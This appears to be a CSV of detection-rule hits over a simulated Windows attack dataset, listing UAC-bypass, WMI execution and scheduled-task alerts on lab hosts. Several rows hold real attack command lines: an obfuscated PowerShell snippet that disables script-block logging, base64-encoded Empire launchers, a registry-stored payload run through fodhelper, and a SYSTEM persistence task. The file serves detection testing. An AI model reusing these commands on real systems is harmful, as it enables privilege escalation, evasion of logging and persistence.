+0bad92ff0908baa5,schtask_create,Suspicious SYSTEM User Process Creation,,,C:\Windows\System32\cscript.exe,"""C:\windows\system32\cscript.exe"" /nologo ""MonitorKnowledgeDiscovery.vbs""",NT AUTHORITY\SYSTEM,WORKSTATION6.theshire.local
+b8e3f2c2a64368a6,schtask_create,Suspicious SYSTEM User Process Creation,,,C:\Windows\System32\cscript.exe,"""C:\windows\system32\cscript.exe"" /nologo ""MonitorKnowledgeDiscovery.vbs""",NT AUTHORITY\SYSTEM,WORKSTATION5.theshire.local
+4f08ddb72bf14412,schtask_create,Suspicious Schtasks Schedule Type With High Privileges,,,C:\Windows\System32\schtasks.exe,"schtasks  /create /F /tn \Microsoft\Windows\SoftwareProtectionPlatform\EventCacheManager /tr ""C:\Windows\system32\cmd.exe /C C:\Windows\System32\notepad.exe"" /sc ONSTART /ru system /S WORKSTATION6",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+a7bc0a8dfa2ce5b6,uac_bypass_fodhelper,AMSI Bypass Pattern Assembly GetType,,,,"IF($PSVERSIOnTABlE.PSVERSioN.MAJOR -ge 3){$6866=[Ref].AsSEmBLy.GETTYpE('System.Management.Automation.Utils').""GetFiE`lD""('cachedGroupPolicySettings','N'+'onPublic,Static');If($6866){$1fE7=$6866.GEtVAlUE($nULL);IF($1fE7['ScriptB'+'lockLogging']){$1fE7['ScriptB'+'lockLogging']['EnableScriptB'+'lockLog",pgustavo,WORKSTATION5.theshire.local
+ef1d69a975f2440d,uac_bypass_fodhelper,Bypass UAC Using DelegateExecute,,,C:\windows\System32\WindowsPowerShell\v1.0\powershell.exe,,SYSTEM,WORKSTATION5.theshire.local
+8528016e171e358a,uac_bypass_fodhelper,Bypass UAC via Fodhelper.exe,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -NoP -NonI -W Hidden -c $x=$((gp HKCU:Software\Microsoft\Windows Update).Update); powershell -NoP -NonI -W Hidden -enc $x",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+0831ccc2a2ace4aa,uac_bypass_fodhelper,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+b72739f3149d1239,uac_bypass_fodhelper,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+3908e622c863b9af,uac_bypass_fodhelper,Group Membership Reconnaissance Via Whoami.EXE,,,C:\Windows\System32\whoami.exe,"""C:\windows\system32\whoami.exe"" /groups",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+d70bbac595cde9a2,uac_bypass_fodhelper,Group Membership Reconnaissance Via Whoami.EXE,,,C:\Windows\System32\whoami.exe,"""C:\windows\system32\whoami.exe"" /groups",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+61c22337085e63cd,uac_bypass_fodhelper,HackTool - Empire PowerShell Launch Parameters,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -NoP -NonI -W Hidden -c $x=$((gp HKCU:Software\Microsoft\Windows Update).Update); powershell -NoP -NonI -W Hidden -enc $x",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+b5a7bfe572a9c565,uac_bypass_fodhelper,HackTool - Empire PowerShell Launch Parameters,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -NoP -NonI -W Hidden -enc SQBGACgAJABQAFMAVgBFAFIAUwBJAE8AbgBUAEEAQgBsAEUALgBQAFMAVgBFAFIAUwBpAG8ATgAuAE0AQQBKAE8AUgAgAC0AZwBlACAAMwApAHsAJAA2ADgANgA2AD0AWwBSAGUAZgBdAC4AQQBzAFMARQBtAEIATAB5AC4ARwBFAFQAVABZAHAARQAoACcAUwB5AHMAdABlAG0ALgBNAG",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+37ab84008c5d2bd4,uac_bypass_fodhelper,HackTool - Empire PowerShell UAC Bypass,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -NoP -NonI -W Hidden -c $x=$((gp HKCU:Software\Microsoft\Windows Update).Update); powershell -NoP -NonI -W Hidden -enc $x",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+18846b9ad79584a1,uac_bypass_fodhelper,Local Accounts Discovery,,,C:\Windows\System32\whoami.exe,"""C:\windows\system32\whoami.exe"" /groups",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+a05c19113a310721,uac_bypass_fodhelper,Local Accounts Discovery,,,C:\Windows\System32\whoami.exe,"""C:\windows\system32\whoami.exe"" /groups",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+da85be137a3a6a0e,uac_bypass_fodhelper,Local Accounts Discovery,,,C:\Windows\System32\whoami.exe,"""C:\windows\system32\whoami.exe""",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+5e3b0c69f3d8ee76,uac_bypass_fodhelper,Net WebClient Casing Anomalies,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -NoP -NonI -W Hidden -enc SQBGACgAJABQAFMAVgBFAFIAUwBJAE8AbgBUAEEAQgBsAEUALgBQAFMAVgBFAFIAUwBpAG8ATgAuAE0AQQBKAE8AUgAgAC0AZwBlACAAMwApAHsAJAA2ADgANgA2AD0AWwBSAGUAZgBdAC4AQQBzAFMARQBtAEIATAB5AC4ARwBFAFQAVABZAHAARQAoACcAUwB5AHMAdABlAG0ALgBNAG",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+13b752714438d46c,uac_bypass_fodhelper,Non Interactive PowerShell Process Spawned,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -NoP -NonI -W Hidden -enc SQBGACgAJABQAFMAVgBFAFIAUwBJAE8AbgBUAEEAQgBsAEUALgBQAFMAVgBFAFIAUwBpAG8ATgAuAE0AQQBKAE8AUgAgAC0AZwBlACAAMwApAHsAJAA2ADgANgA2AD0AWwBSAGUAZgBdAC4AQQBzAFMARQBtAEIATAB5AC4ARwBFAFQAVABZAHAARQAoACcAUwB5AHMAdABlAG0ALgBNAG",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+680554e55ff95aba,uac_bypass_fodhelper,Non Interactive PowerShell Process Spawned,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -NoP -NonI -W Hidden -c $x=$((gp HKCU:Software\Microsoft\Windows Update).Update); powershell -NoP -NonI -W Hidden -enc $x",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+1f7f8c3aec35e36a,uac_bypass_fodhelper,Removal of Potential COM Hijacking Registry Keys,,,C:\windows\System32\WindowsPowerShell\v1.0\powershell.exe,,SYSTEM,WORKSTATION5.theshire.local
+3f0f7a661a687d9e,uac_bypass_fodhelper,Shell Open Registry Keys Manipulation,,,C:\windows\System32\WindowsPowerShell\v1.0\powershell.exe,,SYSTEM,WORKSTATION5.theshire.local
+030a2b49b73b909f,uac_bypass_fodhelper,Suspicious Execution of Powershell with Base64,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -NoP -NonI -W Hidden -c $x=$((gp HKCU:Software\Microsoft\Windows Update).Update); powershell -NoP -NonI -W Hidden -enc $x",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+e0b0b5a6ee181b1a,uac_bypass_fodhelper,Suspicious Execution of Powershell with Base64,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -NoP -NonI -W Hidden -enc SQBGACgAJABQAFMAVgBFAFIAUwBJAE8AbgBUAEEAQgBsAEUALgBQAFMAVgBFAFIAUwBpAG8ATgAuAE0AQQBKAE8AUgAgAC0AZwBlACAAMwApAHsAJAA2ADgANgA2AD0AWwBSAGUAZgBdAC4AQQBzAFMARQBtAEIATAB5AC4ARwBFAFQAVABZAHAARQAoACcAUwB5AHMAdABlAG0ALgBNAG",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+257e477db8e9db0a,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic,,,,$x=$((gp HKCU:Software\Microsoft\Windows Update).Update); powershell -NoP -NonI -W Hidden -enc $x,pgustavo,WORKSTATION5.theshire.local
+034c321e49b68ae3,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+0636b39df7a2edc3,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+084223f18c039428,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+0feeaeb768016d3e,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+14c7d78e67e95aaf,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+1a087343d9f0a794,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+1a7b8e6ed71e8792,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+2498370890b26ad3,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+2629d84bb6e0073d,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+2674f2c2e8dc9125,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+32172c2087688ec9,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+33975bb7a79385be,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+38731dc70a8667a2,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+424c20684cf11be7,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+45690b4c4ca44dbc,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+4895b5379cbc3fed,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+4e5e06ad081e03bb,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+50e64641030c4028,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+5316eb3c353d2c9d,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+5cce81895f75f07c,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+5f97b426688cd194,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+622f4da1b30b58ef,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+6b6c7cc910b62525,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+7231ac0e1c4a816d,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+788670ec801d971d,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+84c76ba2784312e8,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+92d2b112322a0d9b,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+92ff9195dadd73ac,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+949c08e79e12f57d,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+956966e404b6fa0d,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+98a7b3398d198370,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+9a95c647c59a11f6,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+9ca3b43f571e18a0,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+9de5a993af578054,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+a7e500f0abd1ed39,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+a8f991e8e76df9cb,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+ab59ee735ae7d884,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+ab6d183fb2ea5f3b,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+b41cb092faba696f,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+be2e8416337d521d,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+be933b65f7096a2c,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+d720c85e47164b1f,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+d7cce37c73f99645,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+dec7d31cff7c7f6f,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+e2b1a2bbd29c2281,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+e5e26bc7ea6b1788,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+ea26a7836837b103,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+f20b60e59fb8bb58,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+f6f1fe02c5b402b3,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+f845a36d6338f040,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Generic - PowerShell Module,,,,,pgustavo,WORKSTATION5.theshire.local
+180d21a471ae1a49,uac_bypass_fodhelper,Suspicious PowerShell Invocations - Specific,,,,"IF($PSVERSIOnTABlE.PSVERSioN.MAJOR -ge 3){$6866=[Ref].AsSEmBLy.GETTYpE('System.Management.Automation.Utils').""GetFiE`lD""('cachedGroupPolicySettings','N'+'onPublic,Static');If($6866){$1fE7=$6866.GEtVAlUE($nULL);IF($1fE7['ScriptB'+'lockLogging']){$1fE7['ScriptB'+'lockLogging']['EnableScriptB'+'lockLog",pgustavo,WORKSTATION5.theshire.local
+8b7e4a2f1988a49c,wmi_exec_method,AMSI Bypass Pattern Assembly GetType,,,,"IF($PSVersIoNTABle.PSVERsIOn.MAjor -gE 3){$43de2=[reF].AssEmbLY.GEtTypE('System.Management.Automation.Utils').""GetFIE`Ld""('cachedGroupPolicySettings','N'+'onPublic,Static');IF($43de2){$712db=$43dE2.GetVAluE($NUlL);If($712dB['ScriptB'+'lockLogging']){$712dB['ScriptB'+'lockLogging']['EnableScriptB'+'l",pgustavo,WORKSTATION6.theshire.local
+01e9f27c136e662a,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+031bcfc8425e7f7a,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+0ae5bc00a9524fc9,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+14bd098fc68e7df8,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+1bae4634251ec5dc,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+1d752728fda44c7b,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+1d84ebbc1843a3bf,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+1fd5d1ae6aa9c5dc,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+21733d280da471cc,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+21b00ce07d879ddc,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+221e420191b74cf8,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+242323427b95b310,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+2915b30ac2b737cf,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+2abd004a8f8615a9,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+3cf03fd2fc0e084c,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+43eaa9587d753c43,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+4dabea6eb6026d89,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+51cb801dac41a0e7,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+553c6b480e4aa33e,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+56451e1baae96cb7,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+5767429dfbdc5efb,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+579837d5c30a394c,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+5a01cf8586a25625,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+64141f49b1237780,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+65145cc331b28540,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+69dfdfd54c5db65b,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+6a9e7a6d4d7245b5,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+754559f712a7cd60,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+76869ea20b1685db,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+7b48996afb4c683b,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+8982cdb650360d61,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+8f71b4a46a5a3ea9,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+953237f82dc11bb0,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+998333f84862d7a3,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+998801ec15e536f5,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+a194a5e7dee236e0,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+b0dd99144642bc5f,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+c658c34496a360f9,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+c94eb4543a39d082,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+cadb919d5b16c035,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+d17a49115eed1970,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+da64ec0c9a2db820,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+e2296f129dd045e8,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+e9894057cb9807dd,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+ee397862c3c1317a,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+ef372695b26a92c9,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+f40879211b35608e,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+fa3be6fa117c86bc,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+fce39282039f7ee2,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+fe2e6d37ce5b8f07,wmi_exec_method,Alternate PowerShell Hosts - PowerShell Module,,,,,SYSTEM,MORDORDC.theshire.local
+064dcd418855c45f,wmi_exec_method,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+14a1d79821c25356,wmi_exec_method,External Remote SMB Logon from Public IP,,,-,,-,WORKSTATION6.theshire.local
+2ce47320a175eed7,wmi_exec_method,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+3cde22f2c8b3955e,wmi_exec_method,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+5c8d756201f7feef,wmi_exec_method,External Remote SMB Logon from Public IP,,,-,,-,WORKSTATION6.theshire.local
+828f0cf1a2e6f5bd,wmi_exec_method,External Remote SMB Logon from Public IP,,,-,,-,WORKSTATION6.theshire.local
+8bdbe15c5d0184fb,wmi_exec_method,External Remote SMB Logon from Public IP,,,-,,-,WORKSTATION6.theshire.local
+a2e07b9117ca6444,wmi_exec_method,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+57fa3c8db9c746d5,wmi_exec_method,HackTool - Empire PowerShell Launch Parameters,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,C:\Windows\System32\WindowsPowershell\v1.0\powershell -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBlAHIAcwBJAG8ATgBUAEEAQgBsAGUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AQQBqAG8AcgAgAC0AZwBFACAAMwApAHsAJAA0ADMAZABlADIAPQBbAHIAZQBGAF0ALgBBAHMAcwBFAG0AYgBMAFkALgBHAEUAdABUAHkAcABFACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEAZ,THESHIRE\pgustavo,WORKSTATION6.theshire.local
+ae87ae738aa3ac73,wmi_exec_method,Local Accounts Discovery,,,C:\Windows\System32\whoami.exe,"""C:\windows\system32\whoami.exe""",THESHIRE\pgustavo,WORKSTATION6.theshire.local
+7217fc8999b912a0,wmi_exec_method,Net WebClient Casing Anomalies,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,C:\Windows\System32\WindowsPowershell\v1.0\powershell -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBlAHIAcwBJAG8ATgBUAEEAQgBsAGUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AQQBqAG8AcgAgAC0AZwBFACAAMwApAHsAJAA0ADMAZABlADIAPQBbAHIAZQBGAF0ALgBBAHMAcwBFAG0AYgBMAFkALgBHAEUAdABUAHkAcABFACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEAZ,THESHIRE\pgustavo,WORKSTATION6.theshire.local
+eecceece7d4d67a0,wmi_exec_method,Non Interactive PowerShell Process Spawned,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,C:\Windows\System32\WindowsPowershell\v1.0\powershell -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBlAHIAcwBJAG8ATgBUAEEAQgBsAGUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AQQBqAG8AcgAgAC0AZwBFACAAMwApAHsAJAA0ADMAZABlADIAPQBbAHIAZQBGAF0ALgBBAHMAcwBFAG0AYgBMAFkALgBHAEUAdABUAHkAcABFACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEAZ,THESHIRE\pgustavo,WORKSTATION6.theshire.local
+b521730beff36c2c,wmi_exec_method,Password Policy Discovery With Get-AdDefaultDomainPasswordPolicy,,,,"e -Message ($localizedString.MembershipCountMismatch -f $Members.Count, $ExistingMembers.Count);
+            return $false;
+        }
+
+        foreach ($member in $Members)
+        {
+            if ($member -notin $ExistingMembers)
+            {
+                Write-Verbose -Message ($localizedStri",SYSTEM,MORDORDC.theshire.local
+5125042f31a6b760,wmi_exec_method,Potential WMI Lateral Movement WmiPrvSE Spawned PowerShell,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,C:\Windows\System32\WindowsPowershell\v1.0\powershell -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBlAHIAcwBJAG8ATgBUAEEAQgBsAGUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AQQBqAG8AcgAgAC0AZwBFACAAMwApAHsAJAA0ADMAZABlADIAPQBbAHIAZQBGAF0ALgBBAHMAcwBFAG0AYgBMAFkALgBHAEUAdABUAHkAcABFACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEAZ,THESHIRE\pgustavo,WORKSTATION6.theshire.local
+383db468bc010c9e,wmi_exec_method,Suspicious Execution of Powershell with Base64,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,C:\Windows\System32\WindowsPowershell\v1.0\powershell -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBlAHIAcwBJAG8ATgBUAEEAQgBsAGUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AQQBqAG8AcgAgAC0AZwBFACAAMwApAHsAJAA0ADMAZABlADIAPQBbAHIAZQBGAF0ALgBBAHMAcwBFAG0AYgBMAFkALgBHAEUAdABUAHkAcABFACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEAZ,THESHIRE\pgustavo,WORKSTATION6.theshire.local
+4b5c23de7e3a7594,wmi_exec_method,Suspicious PowerShell Invocations - Specific,,,,"IF($PSVersIoNTABle.PSVERsIOn.MAjor -gE 3){$43de2=[reF].AssEmbLY.GEtTypE('System.Management.Automation.Utils').""GetFIE`Ld""('cachedGroupPolicySettings','N'+'onPublic,Static');IF($43de2){$712db=$43dE2.GetVAluE($NUlL);If($712dB['ScriptB'+'lockLogging']){$712dB['ScriptB'+'lockLogging']['EnableScriptB'+'l",pgustavo,WORKSTATION6.theshire.local
